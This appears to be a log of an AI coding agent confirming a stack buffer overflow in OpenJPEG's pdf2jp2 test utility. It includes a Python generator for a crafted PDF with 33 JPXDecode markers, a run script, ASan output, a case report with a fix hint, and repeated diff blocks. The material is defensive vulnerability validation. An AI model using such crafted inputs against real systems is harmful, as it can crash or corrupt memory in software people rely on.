++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+diff --git a/row-validation-output/case-004/reports/case.md b/row-validation-output/case-004/reports/case.md
+index c6594a8612065ccab7dd40faaf905d96290ad1c4..05e7303dda2be603b1d5153f72d97648b56f01f2
+--- a/row-validation-output/case-004/reports/case.md
++++ b/row-validation-output/case-004/reports/case.md
+@@ -2,34 +2,37 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: ASan stack-buffer-overflow
++- Reason: A crafted PDF-like input with 33 separated `JPXDecode` markers causes `tests/pdf2jp2.c::main` to write past the fixed 32-entry `offsets` stack array at line 88.
+ 
+ ## Target
+ 
+ - Repository: /home/kery-qi/yf/openjpeg
+ - Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+ - Worktree dirty at init: True
+-- Binary: /home/kery-qi/yf/openjpeg/build/bin
+-- Binary SHA-256: None
+-- Sanitizer family: 
++- Supplied sanitizer binary path: /home/kery-qi/yf/openjpeg/build/bin
++- Supplied binary SHA-256: None, because the supplied path is a directory
++- Supplied directory contents inspected: `opj_compress`, `opj_decompress`, `opj_dump`, and `libopenjp2.so.2.5.4`
++- Confirming executable: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Confirming executable SHA-256: f97a00733eda6fe28c71667ed13d369e70b411f54df72a955be8f12af45068a6
++- Sanitizer family: ASan
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `tests/pdf2jp2.c` defines a standalone `main` and is not a library API. The repository has a commented-out `add_executable(pdf2jp2 pdf2jp2.c)` line in `tests/CMakeLists.txt`, and the supplied sanitizer build directory does not contain `pdf2jp2`, so the standalone executable was compiled with ASan in this case workspace and run directly with a crafted input.
++- Confirming target: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Auxiliary harness used: no
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: no
++- Harness necessity: Not used; the proof runs the standalone `pdf2jp2` executable source directly.
++- Related library: Not applicable; this case targets executable-contained code in `tests/pdf2jp2.c`.
++- Related library API/entrypoint: Not applicable; the entrypoint is `main`.
++- Harness design rationale: Not used.
++- Harness evidence role: Not used.
+ 
+ ## Workspace
+ 
+@@ -40,7 +43,7 @@
+ - Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs
+ - Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs
+ - Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: source checkout at /home/kery-qi/yf/openjpeg and supplied sanitizer build directory at /home/kery-qi/yf/openjpeg/build/bin
+ 
+ ## Case
+ 
+@@ -48,32 +51,43 @@
+ - File: tests/pdf2jp2.c
+ - Function: main
+ - Type: Buffer Overflow
+-- Notes: 
++- Notes: CSV row 4 supplied as JSON: `{"file":"tests/pdf2jp2.c","function":"main","id":"case-004","type":"Buffer Overflow"}`
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Generator: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
++- Generator SHA-256: 78edda8294183561bb1f56f56855bc7fb9fb8d6bd2a40e60d58b59621bcd3f40
++- Run script: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
++- Run script SHA-256: a1cce06e223bce289559b0006c9a18a462391c38c47655e3eb592bf6030c03a4
++- Input: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf
++- Input SHA-256: 0904c4cc1a74e47444a578330d2c0b9d2cd506773587657748d447f487cd2c66
++- Build command: `cc -g -O1 -fsanitize=address -fno-omit-frame-pointer /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c -o /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan`
++- Confirming command: `/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf`
++- Working directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004
++- Environment: validator defaults, including `ASAN_OPTIONS=abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1`
++- Timeout: 10 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run count: 3 captured sanitizer runs
++- Representative run JSON: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.run.json
++- Representative stderr: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.stderr.txt
++- Reproduction run JSON: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.run.json
++- Reproduction stderr: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.stderr.txt
++- Exit code: -6 in the representative and reproduction runs
++- Sanitizer kind: ASan
++- Relevant excerpt: `ERROR: AddressSanitizer: stack-buffer-overflow`; `WRITE of size 8`; `SUMMARY: AddressSanitizer: stack-buffer-overflow /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88 in main`
++- Relevant stack/source frames: `#0 main /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88`; frame object report shows `[64, 320) 'offsets' (line 55) <== Memory access at offset 320 overflows this variable`
++- Source link: /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88
+ 
+ ## Reasoning
+ 
+-pending
++`main` declares `long offsets[NUMJP2]` with `NUMJP2` fixed at 32. Each time the read loop finds `JPXDecode`, it executes `offsets[c++] = ...` with no check that `c < NUMJP2`. The PoC places 33 `JPXDecode` markers across separate read windows so the loop records one match per window. On the 33rd match, the write goes one element past `offsets`. ASan reports a stack-buffer-overflow at the exact assignment in the suspected function and identifies `offsets` as the overflowed stack object, so the evidence validates this buffer-overflow case.
+ 
+ ## Limitations
+ 
+-pending
++The supplied sanitizer build directory did not include a prebuilt `pdf2jp2` executable; the repository's `tests/CMakeLists.txt` has the `pdf2jp2` target commented out. The confirming run therefore uses a case-local ASan build of the standalone executable source, not one of the supplied `opj_*` binaries. The defect is still tied directly to the target file and function.
+ 
+ ## Remediation Hint
+ 
+-pending
++Before storing into `offsets`, check `c < NUMJP2`; either reject additional JPX streams, grow the offsets storage dynamically, or process each match immediately without accumulating more than the fixed capacity.
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+diff --git a/row-validation-output/case-004/reports/case.md b/row-validation-output/case-004/reports/case.md
+index c6594a8612065ccab7dd40faaf905d96290ad1c4..05e7303dda2be603b1d5153f72d97648b56f01f2
+--- a/row-validation-output/case-004/reports/case.md
++++ b/row-validation-output/case-004/reports/case.md
+@@ -2,34 +2,37 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: ASan stack-buffer-overflow
++- Reason: A crafted PDF-like input with 33 separated `JPXDecode` markers causes `tests/pdf2jp2.c::main` to write past the fixed 32-entry `offsets` stack array at line 88.
+ 
+ ## Target
+ 
+ - Repository: /home/kery-qi/yf/openjpeg
+ - Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+ - Worktree dirty at init: True
+-- Binary: /home/kery-qi/yf/openjpeg/build/bin
+-- Binary SHA-256: None
+-- Sanitizer family: 
++- Supplied sanitizer binary path: /home/kery-qi/yf/openjpeg/build/bin
++- Supplied binary SHA-256: None, because the supplied path is a directory
++- Supplied directory contents inspected: `opj_compress`, `opj_decompress`, `opj_dump`, and `libopenjp2.so.2.5.4`
++- Confirming executable: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Confirming executable SHA-256: f97a00733eda6fe28c71667ed13d369e70b411f54df72a955be8f12af45068a6
++- Sanitizer family: ASan
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `tests/pdf2jp2.c` defines a standalone `main` and is not a library API. The repository has a commented-out `add_executable(pdf2jp2 pdf2jp2.c)` line in `tests/CMakeLists.txt`, and the supplied sanitizer build directory does not contain `pdf2jp2`, so the standalone executable was compiled with ASan in this case workspace and run directly with a crafted input.
++- Confirming target: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Auxiliary harness used: no
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: no
++- Harness necessity: Not used; the proof runs the standalone `pdf2jp2` executable source directly.
++- Related library: Not applicable; this case targets executable-contained code in `tests/pdf2jp2.c`.
++- Related library API/entrypoint: Not applicable; the entrypoint is `main`.
++- Harness design rationale: Not used.
++- Harness evidence role: Not used.
+ 
+ ## Workspace
+ 
+@@ -40,7 +43,7 @@
+ - Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs
+ - Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs
+ - Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: source checkout at /home/kery-qi/yf/openjpeg and supplied sanitizer build directory at /home/kery-qi/yf/openjpeg/build/bin
+ 
+ ## Case
+ 
+@@ -48,32 +51,43 @@
+ - File: tests/pdf2jp2.c
+ - Function: main
+ - Type: Buffer Overflow
+-- Notes: 
++- Notes: CSV row 4 supplied as JSON: `{"file":"tests/pdf2jp2.c","function":"main","id":"case-004","type":"Buffer Overflow"}`
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Generator: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
++- Generator SHA-256: 78edda8294183561bb1f56f56855bc7fb9fb8d6bd2a40e60d58b59621bcd3f40
++- Run script: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
++- Run script SHA-256: a1cce06e223bce289559b0006c9a18a462391c38c47655e3eb592bf6030c03a4
++- Input: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf
++- Input SHA-256: 0904c4cc1a74e47444a578330d2c0b9d2cd506773587657748d447f487cd2c66
++- Build command: `cc -g -O1 -fsanitize=address -fno-omit-frame-pointer /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c -o /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan`
++- Confirming command: `/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf`
++- Working directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004
++- Environment: validator defaults, including `ASAN_OPTIONS=abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1`
++- Timeout: 10 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run count: 3 captured sanitizer runs
++- Representative run JSON: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.run.json
++- Representative stderr: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.stderr.txt
++- Reproduction run JSON: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.run.json
++- Reproduction stderr: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.stderr.txt
++- Exit code: -6 in the representative and reproduction runs
++- Sanitizer kind: ASan
++- Relevant excerpt: `ERROR: AddressSanitizer: stack-buffer-overflow`; `WRITE of size 8`; `SUMMARY: AddressSanitizer: stack-buffer-overflow /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88 in main`
++- Relevant stack/source frames: `#0 main /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88`; frame object report shows `[64, 320) 'offsets' (line 55) <== Memory access at offset 320 overflows this variable`
++- Source link: /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88
+ 
+ ## Reasoning
+ 
+-pending
++`main` declares `long offsets[NUMJP2]` with `NUMJP2` fixed at 32. Each time the read loop finds `JPXDecode`, it executes `offsets[c++] = ...` with no check that `c < NUMJP2`. The PoC places 33 `JPXDecode` markers across separate read windows so the loop records one match per window. On the 33rd match, the write goes one element past `offsets`. ASan reports a stack-buffer-overflow at the exact assignment in the suspected function and identifies `offsets` as the overflowed stack object, so the evidence validates this buffer-overflow case.
+ 
+ ## Limitations
+ 
+-pending
++The supplied sanitizer build directory did not include a prebuilt `pdf2jp2` executable; the repository's `tests/CMakeLists.txt` has the `pdf2jp2` target commented out. The confirming run therefore uses a case-local ASan build of the standalone executable source, not one of the supplied `opj_*` binaries. The defect is still tied directly to the target file and function.
+ 
+ ## Remediation Hint
+ 
+-pending
++Before storing into `offsets`, check `c < NUMJP2`; either reject additional JPX streams, grow the offsets storage dynamically, or process each match immediately without accumulating more than the fixed capacity.
+
+codex
+The English report is written. I’m running the first completion gate now; if it passes, I’ll generate `summary.zh.md` and run the final gate with the Chinese-report requirement.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+Completion check: PASS
+Case: case-004
+Status: confirmed
+Validation mode: executable-poc
+Runs: 3
+
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+diff --git a/row-validation-output/case-004/reports/case.md b/row-validation-output/case-004/reports/case.md
+index c6594a8612065ccab7dd40faaf905d96290ad1c4..05e7303dda2be603b1d5153f72d97648b56f01f2
+--- a/row-validation-output/case-004/reports/case.md
++++ b/row-validation-output/case-004/reports/case.md
+@@ -2,34 +2,37 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: ASan stack-buffer-overflow
++- Reason: A crafted PDF-like input with 33 separated `JPXDecode` markers causes `tests/pdf2jp2.c::main` to write past the fixed 32-entry `offsets` stack array at line 88.
+ 
+ ## Target
+ 
+ - Repository: /home/kery-qi/yf/openjpeg
+ - Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+ - Worktree dirty at init: True
+-- Binary: /home/kery-qi/yf/openjpeg/build/bin
+-- Binary SHA-256: None
+-- Sanitizer family: 
++- Supplied sanitizer binary path: /home/kery-qi/yf/openjpeg/build/bin
++- Supplied binary SHA-256: None, because the supplied path is a directory
++- Supplied directory contents inspected: `opj_compress`, `opj_decompress`, `opj_dump`, and `libopenjp2.so.2.5.4`
++- Confirming executable: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Confirming executable SHA-256: f97a00733eda6fe28c71667ed13d369e70b411f54df72a955be8f12af45068a6
++- Sanitizer family: ASan
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `tests/pdf2jp2.c` defines a standalone `main` and is not a library API. The repository has a commented-out `add_executable(pdf2jp2 pdf2jp2.c)` line in `tests/CMakeLists.txt`, and the supplied sanitizer build directory does not contain `pdf2jp2`, so the standalone executable was compiled with ASan in this case workspace and run directly with a crafted input.
++- Confirming target: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Auxiliary harness used: no
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: no
++- Harness necessity: Not used; the proof runs the standalone `pdf2jp2` executable source directly.
++- Related library: Not applicable; this case targets executable-contained code in `tests/pdf2jp2.c`.
++- Related library API/entrypoint: Not applicable; the entrypoint is `main`.
++- Harness design rationale: Not used.
++- Harness evidence role: Not used.
+ 
+ ## Workspace
+ 
+@@ -40,7 +43,7 @@
+ - Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs
+ - Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs
+ - Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: source checkout at /home/kery-qi/yf/openjpeg and supplied sanitizer build directory at /home/kery-qi/yf/openjpeg/build/bin
+ 
+ ## Case
+ 
+@@ -48,32 +51,43 @@
+ - File: tests/pdf2jp2.c
+ - Function: main
+ - Type: Buffer Overflow
+-- Notes: 
++- Notes: CSV row 4 supplied as JSON: `{"file":"tests/pdf2jp2.c","function":"main","id":"case-004","type":"Buffer Overflow"}`
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Generator: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
++- Generator SHA-256: 78edda8294183561bb1f56f56855bc7fb9fb8d6bd2a40e60d58b59621bcd3f40
++- Run script: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
++- Run script SHA-256: a1cce06e223bce289559b0006c9a18a462391c38c47655e3eb592bf6030c03a4
++- Input: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf
++- Input SHA-256: 0904c4cc1a74e47444a578330d2c0b9d2cd506773587657748d447f487cd2c66
++- Build command: `cc -g -O1 -fsanitize=address -fno-omit-frame-pointer /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c -o /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan`
++- Confirming command: `/home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan /home/kery-qi/yf/openjpeg/row-validation-output/case-004/inputs/many_jpxdecode.pdf`
++- Working directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-004
++- Environment: validator defaults, including `ASAN_OPTIONS=abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1`
++- Timeout: 10 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run count: 3 captured sanitizer runs
++- Representative run JSON: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.run.json
++- Representative stderr: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173540Z.stderr.txt
++- Reproduction run JSON: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.run.json
++- Reproduction stderr: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/runs/20260603T173542Z.stderr.txt
++- Exit code: -6 in the representative and reproduction runs
++- Sanitizer kind: ASan
++- Relevant excerpt: `ERROR: AddressSanitizer: stack-buffer-overflow`; `WRITE of size 8`; `SUMMARY: AddressSanitizer: stack-buffer-overflow /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88 in main`
++- Relevant stack/source frames: `#0 main /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88`; frame object report shows `[64, 320) 'offsets' (line 55) <== Memory access at offset 320 overflows this variable`
++- Source link: /home/kery-qi/yf/openjpeg/tests/pdf2jp2.c:88
+ 
+ ## Reasoning
+ 
+-pending
++`main` declares `long offsets[NUMJP2]` with `NUMJP2` fixed at 32. Each time the read loop finds `JPXDecode`, it executes `offsets[c++] = ...` with no check that `c < NUMJP2`. The PoC places 33 `JPXDecode` markers across separate read windows so the loop records one match per window. On the 33rd match, the write goes one element past `offsets`. ASan reports a stack-buffer-overflow at the exact assignment in the suspected function and identifies `offsets` as the overflowed stack object, so the evidence validates this buffer-overflow case.
+ 
+ ## Limitations
+ 
+-pending
++The supplied sanitizer build directory did not include a prebuilt `pdf2jp2` executable; the repository's `tests/CMakeLists.txt` has the `pdf2jp2` target commented out. The confirming run therefore uses a case-local ASan build of the standalone executable source, not one of the supplied `opj_*` binaries. The defect is still tied directly to the target file and function.
+ 
+ ## Remediation Hint
+ 
+-pending
++Before storing into `offsets`, check `c < NUMJP2`; either reject additional JPX streams, grow the offsets storage dynamically, or process each match immediately without accumulating more than the fixed capacity.
+
+codex
+The English report passed the structural gate with status `confirmed` and mode `executable-poc`. I’m generating the Chinese summary and then running the required final completion check.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/generate_zh_report.py --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004 && python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py --out /home/kery-qi/yf/openjpeg/row-validation-output/case-004 --require-zh-report' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/summary.zh.md
+Completion check: PASS
+Case: case-004
+Status: confirmed
+Validation mode: executable-poc
+Runs: 3
+
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+diff --git a/row-validation-output/case-004/reports/case.md b/row-validation-output/case-004/reports/case.md
+index c6594a8612065ccab7dd40faaf905d96290ad1c4..05e7303dda2be603b1d5153f72d97648b56f01f2
+--- a/row-validation-output/case-004/reports/case.md
++++ b/row-validation-output/case-004/reports/case.md
+@@ -2,34 +2,37 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: ASan stack-buffer-overflow
++- Reason: A crafted PDF-like input with 33 separated `JPXDecode` markers causes `tests/pdf2jp2.c::main` to write past the fixed 32-entry `offsets` stack array at line 88.
+ 
+ ## Target
+ 
+ - Repository: /home/kery-qi/yf/openjpeg
+ - Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+ - Worktree dirty at init: True
+-- Binary: /home/kery-qi/yf/openjpeg/build/bin
+-- Binary SHA-256: None
+-- Sanitizer family: 
++- Supplied sanitizer binary path: /home/kery-qi/yf/openjpeg/build/bin
++- Supplied binary SHA-256: None, because the supplied path is a directory
++- Supplied directory contents inspected: `opj_compress`, `opj_decompress`, `opj_dump`, and `libopenjp2.so.2.5.4`
++- Confirming executable: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Confirming executable SHA-256: f97a00733eda6fe28c71667ed13d369e70b411f54df72a955be8f12af45068a6
++- Sanitizer family: ASan
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `tests/pdf2jp2.c` defines a standalone `main` and is not a library API. The repository has a commented-out `add_executable(pdf2jp2 pdf2jp2.c)` line in `tests/CMakeLists.txt`, and the supplied sanitizer build directory does not contain `pdf2jp2`, so the standalone executable was compiled with ASan in this case workspace and run directly with a crafted input.
++- Confirming target: /home/kery-qi/yf/openjpeg/row-validation-output/case-004/build/pdf2jp2_asan
++- Auxiliary harness used: no
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: no
++- Harness necessity: Not used; the proof runs the standalone `pdf2jp2` executable source directly.
++- Related library: Not applicable; this case targets executable-contained code in `tests/pdf2jp2.c`.
